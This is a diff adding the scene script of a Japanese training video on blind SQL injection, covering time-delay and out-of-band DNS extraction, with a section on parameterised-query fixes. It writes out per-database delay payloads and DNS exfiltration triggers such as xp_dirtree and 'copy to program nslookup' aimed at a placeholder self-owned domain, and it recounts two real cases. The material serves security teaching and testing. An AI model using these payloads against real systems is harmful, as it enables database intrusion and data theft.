@@ -1,0 +1,210 @@
+{
+ "title": "ブラインド SQLi：遅延と帯域外(OAST)で抜く",
+ "date": "2026-12-17",
+ "voice": "ja-JP-NanamiNeural",
+ "scenes": [
+  {
+   "type": "title",
+   "series": "SQL INJECTION",
+   "eyebrow": "BLIND · TIME DELAY · OAST",
+   "title": "blind を『遅延』と『帯域外』で抜く",
+   "chips": [
+    "time-based",
+    "OAST / DNS",
+    "対策=パラメータ化"
+   ],
+   "narration": "今日はエスキューエル・インジェクションの続きで、ブラインドの後半です。結果もエラーも、応答の変化すら返らない型を、二つの観測点で攻めます。一つは、クエリをわざと遅らせて真偽を測る時間ベース。もう一つは、ディーエヌエスなど帯域外の通信で引き出すオーエーエスティーです。最後に、防ぎ方はやはりプレースホルダだという話まで、診断の手順で追います。",
+   "captions": [
+    "応答に何も返らないblindの後半",
+    "時間ベース: わざと遅らせて真偽を測る",
+    "OAST: DNSなど帯域外で引き出す"
+   ]
+  },
+  {
+   "series": "BLIND",
+   "eyebrow": "NO OUTPUT, NO ERROR",
+   "title": "blind とは：観測できる副作用に真偽を乗せる",
+   "chips": [
+    "blind"
+   ],
+   "note": "blind = <b>クエリ結果も DB エラーも応答に出ない</b>状態。UNION は結果が見えないと効かないので、観測できる副作用に真偽を乗せて 1 ビットずつ引く。<div class=\"tlist\"><div><span class=\"n\">•</span>応答の文面・長さ・ステータスの差（ブーリアン）</div><div><span class=\"n\">•</span>条件付きの DB エラー（<code>CASE WHEN ... THEN 1/0</code>）</div><div><span class=\"n\">•</span>今日の主役：<b>応答時間の差（時間遅延）</b>と、<b>外向き通信（OAST）</b></div></div>",
+   "narration": "まず前提です。ブラインドとは、クエリの結果もデータベースのエラーも応答に出ない状態。ユニオンは結果が見えないと効きません。そこで、観測できる副作用に真偽を乗せ、一ビットずつ引きます。副作用は、応答の文面や長さの差、条件付きのエラー、そして今日の主役である応答時間の差と、外向きの通信です。",
+   "captions": [
+    "結果もエラーも応答に出ない",
+    "UNIONは結果が見えないと効かない",
+    "観測できる副作用に真偽を乗せる"
+   ]
+  },
+  {
+   "series": "TIME",
+   "eyebrow": "DELAY = TRUE",
+   "title": "時間遅延：真のときだけ応答を遅らせる",
+   "chips": [
+    "WAITFOR DELAY",
+    "pg_sleep / SLEEP"
+   ],
+   "log": {
+    "head": "Burp Repeater · 条件付き遅延（出力サンプル・値はダミー）",
+    "rows": [
+     "MSSQL     : '; IF (1=1) WAITFOR DELAY '0:0:10'--   → 約10秒遅れる",
+     "MSSQL     : '; IF (1=2) WAITFOR DELAY '0:0:10'--   → 即返る",
+     {
+      "t": "PostgreSQL: ... AND (SELECT pg_sleep(10)) ...",
+      "hl": true
+     },
+     "MySQL     : ... AND SLEEP(10) ...",
+     "Oracle    : ... || dbms_pipe.receive_message(('a'),10)"
+    ]
+   },
+   "note": "SQL は同期処理なので、<b>クエリを遅らせれば HTTP 応答も遅れる</b>。真のときだけ遅延を発火させ、応答時間から条件の真偽を読む。遅延関数は DB ごとに違う：<div class=\"tlist\"><div><span class=\"n\">•</span>MSSQL <code>WAITFOR DELAY '0:0:10'</code> / PostgreSQL <code>pg_sleep(10)</code></div><div><span class=\"n\">•</span>MySQL <code>SLEEP(10)</code> / Oracle <code>dbms_pipe.receive_message(('a'),10)</code></div></div>",
+   "narration": "時間遅延です。エスキューエルは同期処理なので、クエリを遅らせれば応答も遅れます。真のときだけ遅延を発火させ、応答時間から真偽を読みます。関数はデータベースごとに違い、エムエスエスキューエルはウェイトフォー・ディレイ、ポストグレスはピージー・スリープ、マイエスキューエルはスリープ、オラクルはディービーエムエス・パイプ・レシーブ・メッセージです。図のように、真の条件だけ約十秒遅れ、偽は即返れば、注入が成立しています。",
+   "captions": [
+    "SQLは同期→遅らせれば応答も遅れる",
+    "真のときだけ遅延を発火",
+    "MSSQL WAITFOR / PG pg_sleep / MySQL SLEEP"
+   ]
+  },
+  {
+   "series": "EXTRACT",
+   "eyebrow": "ONE CHAR AT A TIME",
+   "title": "抽出：SUBSTRING で 1 文字ずつ遅延に乗せる",
+   "chips": [
+    "SUBSTRING",
+    "二分探索"
+   ],
+   "note": "遅延に <code>SUBSTRING</code>（一部 DB は <code>SUBSTR</code>）と比較を組み合わせ、<b>真のときだけ遅れる</b>ようにして値を 1 文字ずつ推測する。<div class=\"chk\">例：パスワードの n 文字目が 'm' より大きいとき遅延 → 二分探索で 1 文字確定、を全桁繰り返す（抽出は数文字の確認までに留める）</div>",
+   "narration": "抽出です。遅延に、サブストリングと比較を組み合わせます。たとえば、パスワードのエヌ文字目が、ある文字より大きいときだけ遅延する、という形にすれば、二分探索で一文字ずつ確定できます。これを全桁繰り返しますが、診断では手法の成立確認、数文字までに留めます。",
+   "captions": [
+    "SUBSTRINGと比較を遅延に組み合わせ",
+    "真のときだけ遅れる形にする",
+    "二分探索で1文字ずつ・確認は数文字"
+   ]
+  },
+  {
+   "series": "EXAMPLE",
+   "eyebrow": "ITFLOW CVE-2026-54597",
+   "title": "実例：エスケープが効かない数値文脈 (INTERVAL)",
+   "chips": [
+    "time-based",
+    "INTERVAL"
+   ],
+   "log": {
+    "head": "ITFlow agent/ajax.php · expires の文脈（概念・値はダミー）",
+    "rows": [
+     "正: ... INTERVAL <expires> DAY ...   ← expires は裸の数値",
+     {
+      "t": "注入: expires = 1 の位置に SLEEP ベースの条件を差し込む",
+      "hl": true
+     },
+     "sanitizeInput() = mysqli_real_escape_string()",
+     "→ クォートで囲む文脈しか守らない = 数値文脈はゼロの保護",
+     "確認: 応答が約2秒遅れれば注入成立 (High / 8.3)"
+    ]
+   },
+   "note": "ITFlow（IT 業務管理 OSS）の <code>CVE-2026-54597</code>。共有リンク生成の <code>expires</code> が MySQL の <code>INTERVAL</code> 式に<b>クォートせず</b>入る。<code>mysqli_real_escape_string()</code> はクォート文脈しか守らないため無力で、`SLEEP` で約 2 秒の遅延を確認できた（認証あり・time-based blind）。",
+   "narration": "実例です。アイティーフロー、シーブイイー・二〇二六・五四五九七。共有リンク生成のエクスパイアーズが、マイエスキューエルのインターバル式に、クォートされずに入ります。サニタイズ入力はマイエスキューエルアイ・リアル・エスケープ・ストリングを呼ぶだけで、これはクォートで囲む文脈しか守りません。だから数値の文脈ではゼロの保護。認証済みなら、スリープを入れて応答が約二秒遅れるかで、成立を確認できました。",
+   "captions": [
+    "ITFlow CVE-2026-54597",
+    "expiresがINTERVALの裸の数値に入る",
+    "エスケープは数値文脈で無力",
+    "SLEEPで約2秒遅延→成立"
+   ]
+  },
+  {
+   "series": "OAST",
+   "eyebrow": "ASYNC = OUT-OF-BAND",
+   "title": "帯域外(OAST)：非同期で時間差も使えないとき",
+   "chips": [
+    "OAST",
+    "DNS"
+   ],
+   "note": "クエリが<b>別スレッドで非同期</b>に走ると、結果・エラー・時間のどれも応答に出ない。自分の管理するサーバーへ<b>外向き通信</b>を起こさせ、着信の有無と中身でデータを読む。<div class=\"tlist\"><div><span class=\"n\">•</span>最有力は <b>DNS</b>（多くの本番網は DNS の外向きを素通りさせる）</div><div><span class=\"n\">•</span>Burp Collaborator は Pro 専用。Community 版は自前の DNS/受け口で代用</div></div>",
+   "narration": "帯域外、オーエーエスティーです。クエリが別スレッドで非同期に走ると、結果もエラーも時間も応答に出ません。そこで、自分の管理するサーバーへ外向きの通信を起こさせ、着信の有無と中身でデータを読みます。最も効くのはディーエヌエス。多くの本番網はディーエヌエスの外向きを素通りさせるからです。バープ・コラボレーターはプロ専用なので、コミュニティ版では自前のディーエヌエスや受け口で代用します。",
+   "captions": [
+    "非同期だと結果・エラー・時間が出ない",
+    "外向き通信の着信でデータを読む",
+    "最有力はDNS / CollaboratorはPro"
+   ]
+  },
+  {
+   "series": "OAST-DNS",
+   "eyebrow": "TRIGGER A LOOKUP",
+   "title": "DNS 着信を起こす：DB 別のトリガ",
+   "chips": [
+    "xp_dirtree",
+    "DNS exfil"
+   ],
+   "log": {
+    "head": "DNS 着信トリガ（出力サンプル・サブドメインはダミー）",
+    "rows": [
+     {
+      "t": "MSSQL     : exec master..xp_dirtree '//<値>.<自前ドメイン>/a'",
+      "hl": true
+     },
+     "Oracle    : UTL_INADDR.get_host_address('<自前>') / 未修正機は EXTRACTVALUE(xmltype(...))",
+     "PostgreSQL: copy (SELECT '') to program 'nslookup <自前>'",
+     "MySQL(Win): LOAD_FILE('\\\\<自前>\\a')",
+     "→ 自前DNSに Q: <値>.<自前ドメイン> の着信が立つ"
+    ]
+   },
+   "note": "抽出値を部分クエリで作り、<b>ホスト名の先頭ラベルに連結</b>して名前解決させる。着信ログにその値が現れる。<div class=\"chk\">1 ラベル 63 文字・英数字ハイフンのみ（RFC 1035）。長い値は SUBSTRING で分割、記号は REPLACE で置換</div>",
+   "narration": "ディーエヌエス着信の起こし方です。エムエスエスキューエルはエックスピー・ディレクトリツリーにユーエヌシーのパスを向け、名前解決を起こします。オラクルはユーティーエル・アイエヌアドレスやエクストラクトバリュー、ポストグレスはコピー・トゥ・プログラムでエヌエスルックアップ、マイエスキューエルはウィンドウズ限定でロードファイルです。抽出したい値を部分クエリで作り、ホスト名の先頭ラベルに連結すれば、着信ログにその値が現れます。ラベルは六十三文字、英数字とハイフンだけという制約があるので、長い値はサブストリングで分割します。",
+   "captions": [
+    "MSSQLはxp_dirtreeでUNC名前解決",
+    "Oracle/PG/MySQLで関数が違う",
+    "値をサブドメインに載せて着信ログで読む",
+    "63文字・英数ハイフンの制約に注意"
+   ]
+  },
+  {
+   "series": "EXAMPLE",
+   "eyebrow": "NETSPI DNS EGRESS",
+   "title": "実例：xp_dirtree で 1 回で抜いた診断",
+   "chips": [
+    "MSSQL",
+    "DNS egress"
+   ],
+   "note": "NetSPI の診断記事。Excel 出力機能（<code>POST /api/report</code>→後から <code>ExportToExcel</code>）が注入点で、出力も時間差も使いにくい blind。<code>WAITFOR DELAY</code> で backend を MSSQL と確定後、<code>master.dbo.xp_dirtree</code> で DNS 着信を起こし、<code>DB_NAME()</code>・<code>@@SERVERNAME</code>・<code>@@VERSION</code> を <code>SUBSTRING</code>/<code>REPLACE</code> でラベルに載せ、<b>1 リクエストで抜いた</b>。",
+   "narration": "実例です。ネットエスピーアイの診断記事。エクセル出力機能が注入点で、出力も時間差も使いにくいブラインドでした。ウェイトフォー・ディレイでバックエンドをエムエスエスキューエルと確定した後、マスター・ディービーオー・エックスピー・ディレクトリツリーでディーエヌエス着信を起こし、ディービーネームやアットアット・バージョンを、サブストリングとリプレースで整形してラベルに載せ、一リクエストで抜きました。時間ベースより速く、確実だったわけです。",
+   "captions": [
+    "NetSPIの診断記事",
+    "WAITFORでMSSQLと確定",
+    "xp_dirtreeでDNS着信",
+    "DB名・版を1リクエストで抜いた"
+   ]
+  },
+  {
+   "series": "FIX",
+   "eyebrow": "ESCAPE != PARAMETERIZE",
+   "title": "直し方：エスケープでなくプレースホルダ",
+   "chips": [
+    "パラメータ化",
+    "allowlist"
+   ],
+   "note": "<b>見つけ方は高度でも、防ぎ方は通常の SQLi と同じ</b>＝入力がクエリ構造を変えられないようにするプレースホルダ。<div class=\"cmp\"><div><div class=\"h\">× エスケープ頼み</div><div>クォート文脈しか守らない。数値・識別子文脈は素通り（ITFlow の INTERVAL）</div></div><div><div class=\"h\">○ バインド＋allowlist</div><div>値はプレースホルダで束縛。<code>ORDER BY</code> の列名・方向や <code>INTERVAL</code> はバインド不可→固定候補から選ぶ</div></div></div>",
+   "narration": "直し方です。見つけ方は高度でも、防ぎ方は通常のエスキューエル・インジェクションと同じ。入力がクエリの構造を変えられないようにするプレースホルダが本筋です。エスケープ頼みは、クォート文脈しか守らず、数値や識別子の文脈は素通り。アイティーフローのインターバルが実例です。正解は、値はプレースホルダで束縛し、オーダー・バイの列名や方向、インターバルのようにバインドできない部分は、固定の候補から選ぶ、許可リストです。",
+   "captions": [
+    "防ぎ方は通常SQLiと同じ=パラメータ化",
+    "エスケープは数値・識別子文脈で無力",
+    "バインドできない所はallowlist"
+   ]
+  },
+  {
+   "series": "CHECKLIST",
+   "eyebrow": "TODAY'S CHECK",
+   "title": "今日のチェックリスト",
+   "chips": [
+    "blind",
+    "OAST"
+   ],
+   "note": "<div class=\"chk\">① 結果もエラー差も出ない入口は、まず遅延（WAITFOR/pg_sleep/SLEEP）を 1 回入れ応答時間を手測り</div><div class=\"chk\">② 真偽を交互に送り、揺らぎでなく条件連動の遅れか確認</div><div class=\"chk\">③ 時間差も使えない非同期は OAST（まず値を載せず DNS 着信だけ起こす）</div><div class=\"chk\">④ Community 版は Collaborator 無し→自前の受け口。破壊操作に撃たない、抽出は数文字で確認</div>",
+   "narration": "最後に今日のチェックリストです。一つ、結果もエラー差も出ない入口は、まず遅延を一回入れ、応答時間を手で測る。二つ、真偽を交互に送り、ネットワークの揺らぎでなく条件に連動した遅れかを確認する。三つ、時間差も使えない非同期は、オーエーエスティーで、まず値を載せずディーエヌエス着信だけ起こす。四つ、コミュニティ版はコラボレーターが無いので自前の受け口で代用し、壊す操作には撃たず、抽出は数文字の確認までに留めます。",
+   "captions": [
+    "遅延を1回入れ応答時間を手測り",
+    "真偽を交互に送り条件連動を確認",
+    "非同期はOAST(まず着信だけ)",
+    "破壊操作に撃たない・数文字で確認"
+   ]
+  }
+ ]
+}
